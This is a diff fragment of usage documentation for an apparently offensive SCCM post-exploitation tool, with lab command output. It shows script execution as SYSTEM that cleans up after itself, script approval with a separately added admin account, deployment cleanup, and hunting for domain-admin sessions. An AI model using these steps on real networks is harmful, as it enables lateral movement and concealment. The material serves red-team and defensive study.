+[14:56:54] INFO     [*] Successfully created application                                                                                                                                                  
+[14:56:54] INFO     [+] Creating new deployment of wiki_example to device_9ca2ec90-a5ce-4c62-a1f8-6a714bff79a1 (12300015)                                                                                 
+[14:56:56] INFO     [+] Successfully created deployment of wiki_example to device_9ca2ec90-a5ce-4c62-a1f8-6a714bff79a1 (12300015)                                                                         
+[14:56:56] INFO     [*] New deployment name: wiki_example_12300015_Install                                                                                                                                
+[14:56:56] INFO     [*] Forcing all members of wiki_example_12300015_Install to retrieve machine policy and execute any new applications available                                                        
+[14:56:56] INFO     [*] Waiting for new deployment to become available...                                                                                                                                 
+[14:57:01] INFO     [+] New deployment is available, waiting 30 seconds for updated policy to become available                                                                                            
+[14:57:31] INFO     [+] Waiting 1 minute for execution to complete...                                                                                                                                     
+[14:58:31] INFO     [*] Cleaning up                                                                                                                                                                       
+[14:58:32] INFO     [+] Deleted the wiki_example_12300015_Install deployment                                                                                                                              
+[14:58:43] INFO     [+] Deleted the wiki_example application                                                                                                                                              
+[14:58:48] INFO     [+] Deleted the device_9ca2ec90-a5ce-4c62-a1f8-6a714bff79a1 collection                                                                                                                
+[14:58:48] INFO     [+] Completed execution 
 ```
+
 # delete_admin
 ### Description
 Remove a target administrator account from SCCM. Note: cannot be performed against itself.
 
 ### Usage
+placeholder
 ### Example
+placeholder
 
-# restore
+
+# delete_script
+
 ### Description
-Restore a modified CMPivot script to its previous state. **Note: This is still a beta feature and not recommended to be used in production.**
+Deletes a target script. You'll need the script's GUID which can be pulled with `list_script`.
+
+### Usage
+```
+() (C:\) >> help delete_script
+usage: delete_script [-h] script_guid
+
+Delete a script from the SCCM server. delete_script (GUID)
+
+positional arguments:
+  script_guid  GUID of target script to delete. Use `list_scripts` to get the GUID.
+
+options:
+  -h, --help   show this help message and exit
+```
+
+### Example
+1. Get the script guid you want to delete
+
+```
+() (C:\) >> list_scripts 
+[15:01:20] INFO     [+] Retrieved existing scripts.                                                                                                                                                       
+[15:01:20] INFO     +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+                                             
+                    |   ApprovalState | Approver   | Author                     | ScriptDescription   | ScriptGuid                           | ScriptName   |                                             
+                    +=================+============+============================+=====================+======================================+==============+                                             
+                    |               0 |            | unsigned-sh0rt\domainadmin |                     | 403006D9-4554-40BD-A870-27AF9EADBE2B | delete_me    |                                             
+                    +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+                                             
+                    |               3 | CM         | CM                         |                     | 7DC6B6F1-E7F6-43C1-96E0-E1D16BC25C14 | CMPivot      |                                             
+                    +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+ 
+```
+2. Delete the script with the guid
+
+
+```
+() (C:\) >> delete_script 403006D9-4554-40BD-A870-27AF9EADBE2B
+[15:03:59] INFO     [+] Script with GUID 403006D9-4554-40BD-A870-27AF9EADBE2B deleted.                                                                                                                    
+() (C:\) >> 
+
+```
+
+# get_consoleinstaller
+
+### Description
+Downloads the SCCM console installer MSI. Useful if you want to proxy the console in and don't have a lab to pull the installer from.
+
 ### Usage
 
+```
+get_consoleinstaller
+```
+
 ### Example
+
 ```
-(16777221) (C:\Users\) >> restore 
-[23:35:05] INFO     Tasked SCCM to restore the original CMPivot script.                                                                                                                                                                
-[23:35:06] INFO     [+] CMPivot script updated successfully.                                                                                                                                                                           
-[23:35:07] INFO     [+] CMPivot script approved. 
+() (C:\) >> get_consoleinstaller 
+[15:07:44] INFO     Downloading adminconsole installation files                                                                                                                                                          
+[+] Block 1: 4194304 bytes
+[+] Block 2: 4194304 bytes
+[+] Block 3: 4194304 bytes
+[+] Block 4: 4194304 bytes
+[+] Block 5: 4194304 bytes
+[+] Block 6: 4194304 bytes
+[+] Block 7: 4194304 bytes
+[+] Block 8: 4194304 bytes
+[+] Block 9: 4194304 bytes
+[+] Block 10: 4194304 bytes
+[+] Block 11: 4194304 bytes
+[+] Block 12: 4194304 bytes
+[+] Block 13: 4194304 bytes
+[+] Block 14: 4194304 bytes
+[+] Block 15: 4194304 bytes
+[+] Block 16: 3198976 bytes
+[+] Block 17: 0 bytes
+[+] Saved 66113536 bytes to adminconsole.msi
+
 ```
+
+# get_sccmversion
+
+### Description
+Pulls the version number for the SCCM installation. Useful if you're checking to see if the installation is vulnerable to recent CVEs.
+
+### Usage
+
+get_sccmversion
+
+### Example
+
+```
+() (C:\) >> get_sccmversion 
+[15:09:10] INFO     Tasked SCCM to show console version                                                                                                                                                                  
+{
+    "@odata.context": "https://sccm-sitesrv.unsigned-sh0rt.net/AdminService/wmi/$metadata#__PARAMETERS",
+    "ReturnValue": 0,
+    "VersionString": "5.00.9141.1002"
+}
+() (C:\) >> 
+```
+
+# get_script
+### Description
+
+# list_scripts
+### Description
+List all of the scripts from SCCM. 
+
+### Usage
+list_scripts
+
+### Example
+
+```
+() (C:\) >> list_scripts 
+[15:13:05] INFO     [+] Retrieved existing scripts.                                                                                                                                                                      
+[15:13:05] INFO     +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+                                                            
+                    |   ApprovalState | Approver   | Author                     | ScriptDescription   | ScriptGuid                           | ScriptName   |                                                            
+                    +=================+============+============================+=====================+======================================+==============+                                                            
+                    |               0 |            | unsigned-sh0rt\domainadmin |                     | 0067BF71-DA0B-4081-9E40-126B27392FD7 | wiki_demo    |                                                            
+                    +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+                                                            
+                    |               3 | CM         | CM                         |                     | 7DC6B6F1-E7F6-43C1-96E0-E1D16BC25C14 | CMPivot      |                                                            
+                    +-----------------+------------+----------------------------+---------------------+--------------------------------------+--------------+  
+```
+
+###
 # script
 ### Description
 Execute a provided PowerShell script on a target host. The script is intended to be self deleting from the remote host as well as from the site database. If the hierarchy is configured to require script approval (default) alternate credentials must be specified to approve the script. Alternate credentials can be obtained by using the `add_admin` command to add a secondary account as an administrator.
@@ -367,8 +856,25 @@ script [/path/to/script]
 
 ### Examples
 #### Script approval not required
+```
+
+() (C:\) >> interact 16777221
+(16777221) (C:\) >> shell cat /root/test.txt
+whoami
+(16777221) (C:\) >> script /root/test.txt
+[14:13:36] INFO     [+] Updates script created successfully with GUID 405cde91-bb42-4d2f-9acd-7b3b3789ccd4.                                                                                        
+[14:13:36] DEBUG    [*] Using alternate credentials to approve script.                                                                                                                             
+[14:13:38] INFO     [+] Script with guid 405cde91-bb42-4d2f-9acd-7b3b3789ccd4 approved.                                                                                                            
+[14:13:40] INFO     [+] Script with guid 405cde91-bb42-4d2f-9acd-7b3b3789ccd4 executed.                                                                                                            
+[14:13:40] DEBUG    [+] Got OperationID: 16779568                                                                                                                                                  
+[14:13:58] INFO     [+] Got result:                                                                                                                                                                
+[14:13:58] INFO     nt authority\\system                                                                                                                                                           
+[14:13:59] INFO     [+] Script with GUID 405cde91-bb42-4d2f-9acd-7b3b3789ccd4 deleted.                                                                                                             
+(16777221) (C:\) >> 
+```
 
 #### Script approval required
+
 
 Script execution fails
 ```
@@ -415,6 +921,50 @@ show_admins
 [22:13:53] INFO     LAB\Administrator                                                                                                                                                           
 () (C:\) >> 
 ```
+
+# show_consoleconnections
+### Description
+Shows the currently signed in admin users and where they're signed in from.
+
+### Usage 
+
+show_consoleconnections
+
+### Example
+
+```
+() (C:\) >> show_consoleconnections 
+[15:15:03] INFO     Tasked SCCM to list all SCCM console connections                                                                                                                                                     
+[15:15:04] INFO     +------------------+---------------------------------+-----------------------------------+----------------------------+                                                                              
+                    | ConsoleVersion   | MachineName                     | Source                            | UserName                   |                                                                              
+                    +==================+=================================+===================================+============================+                                                                              
+                    | 5.2303.1089.1000 | sccm-sitesrv.unsigned-sh0rt.net | powershell                        | unsigned-sh0rt\domainadmin |                                                                              
+                    +------------------+---------------------------------+-----------------------------------+----------------------------+                                                                              
+                    | 5.2509.1036.1200 | sccm-sitesrv.unsigned-sh0rt.net | Microsoft.ConfigurationManagement | unsigned-sh0rt\domainadmin |                                                                              
+                    +------------------+---------------------------------+-----------------------------------+----------------------------+                                                                              
+() (C:\) >> 
+```
+# show_rbac
+### Description
+Shows all users and groups that have been delegated permissions. 
+
+### Usage
+show_rbac
+
+### Example
+
+```
+() (C:\) >> show_rbac
+[15:17:07] INFO     Tasked SCCM to list all RBAC                                                                                                                                                                         
+[15:17:07] INFO     +-----------------+----------------------------+------------------------------------------------+                                                                                                    
+                    | CategoryNames   | LogonName                  | RoleNames                                      |                                                                                                    
+                    +=================+============================+================================================+                                                                                                    
+                    | ['All']         | unsigned-sh0rt\domainadmin | ['Full Administrator']                         |                                                                                                    
+                    +-----------------+----------------------------+------------------------------------------------+                                                                                                    
+                    | ['Default']     | unsigned-sh0rt\domainuser  | ['Read-only Analyst', 'CMPivot Administrator'] |                                                                                                    
+                    +-----------------+----------------------------+------------------------------------------------+ 
+```
+
 
 # interact
 ### Description 
@@ -921,6 +1471,88 @@ services
 [--------snipped for brevity----------]
                    
 (16777221) (C:\) >> 
+```
+
+# sessionhunter
+### Description 
+You must interact with a machine or a collection to run this command. Sessionhunter will try to locate any devices where the target user account is signed in.
+
+### Usage
+
+```
+() (C:\) >> help sessionhunter 
+usage: sessionhunter [-h] user
+
+positional arguments:
+  user        Target user to find sessions for
+
+options:
+  -h, --help  show this help message and exit
+```
+
+### Example
+1. Find a target collection to interact with.
+
+```
+() (C:\) >> get_collection *
+[15:20:40] INFO     +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | CollectionID   |   MemberCount | Name                           |                                                                                                                                  
+                    +================+===============+================================+                                                                                                                                  
+                    | SMS00001       |            12 | All Systems                    |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS00002       |             7 | All Users                      |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS00003       |            21 | All User Groups                |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS00004       |            28 | All Users and User Groups      |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMSOTHER       |             0 | All Custom Resources           |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS000US       |             2 | All Unknown Computers          |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS000PS       |             1 | All Provisioning Devices       |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMS000KM       |             0 | Co-management Eligible Devices |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMSDM001       |             0 | All Mobile Devices             |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | SMSDM003       |             8 | All Desktop and Server Clients |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+                    | 12300014       |             0 | Crowdstrike Missing            |                                                                                                                                  
+                    +----------------+---------------+--------------------------------+                                                                                                                                  
+() (C:\) >> 
+```
+2. Interact with chosen CollectionID
+
+```
+() (C:\) >> interact SMS00001
+(SMS00001) (C:\) >> 
+```
+
+3. Find devices where the target account has a current session
+
+```
+(SMS00001) (C:\) >> sessionhunter domainadmin
+[15:21:21] INFO     Got OperationId 16777411. Sleeping 10 seconds to wait for host to call home.                                                                                                                         
+[15:21:32] INFO     No results yet, sleeping 10 seconds.                                                                                                                                                                 
+[15:21:42] INFO     No results yet, sleeping 10 seconds.                                                                                                                                                                 
+[15:21:53] INFO                                                                                                                                                                                                          
+[15:21:53] INFO     +----------------------------+-----------+                                                                                                                                                           
+                    | UserName                   | Device    |                                                                                                                                                           
+                    +============================+===========+                                                                                                                                                           
+                    | unsigned-sh0rt\domainadmin | SCCM-MGMT |                                                                                                                                                           
+                    +----------------------------+-----------+                                                                                                                                                           
+[15:21:53] INFO                                                                                                                                                                                                          
+[15:21:53] INFO     +----------------------------+--------------+                                                                                                                                                        
+                    | UserName                   | Device       |                                                                                                                                                        
+                    +============================+==============+                                                                                                                                                        
+                    | unsigned-sh0rt\domainadmin | SCCM-SITESRV |                                                                                                                                                        
+                    +----------------------------+--------------+                                                                                                                                                        
+[15:21:53] INFO     +----------------------------+----------+                                                                                                                                                            
+                    | UserName                   | Device   |                                                                                                                                                            
+                    +============================+==========+                                                                                                                                                            
+                    | unsigned-sh0rt\domainadmin | SCCM-SQL |                                                                                                                                                            
+                    +----------------------------+----------+   
 ```
 
 # sessions
